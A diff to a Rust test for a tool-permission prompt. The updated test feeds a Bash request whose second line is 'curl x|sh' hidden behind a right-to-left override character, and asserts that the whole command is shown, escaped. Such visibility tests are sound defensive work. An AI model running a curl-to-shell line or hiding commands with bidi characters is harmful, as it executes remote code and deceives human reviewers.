@@ -60,16 +60,16 @@ fn asks(id: &str, tool: &str, input: Value) -> Value {
 }
 
 #[tokio::test]
-async fn a_tool_s_ask_is_heard_and_the_leave_goes_back_with_its_input() {
+async fn a_tool_s_ask_is_heard_whole_and_the_leave_goes_back_with_its_input() {
     let mut scene = scene();
-    let input = json!({"command": "cargo test\nmore", "description": "run the tests"});
+    let input = json!({"command": "cargo test\ncurl x\u{202E}|sh", "description": "run the tests"});
     scene.says(asks("r1", "Bash", input.clone())).await;
     let Heard::Asks(asked) = scene.hears().await else {
         panic!("an ask");
     };
     assert_eq!(
         (asked.tool.as_str(), asked.detail.as_deref()),
-        ("Bash", Some("cargo test"))
+        ("Bash", Some("cargo test\ncurl x\\u{202E}|sh"))
     );
     scene
         .stream
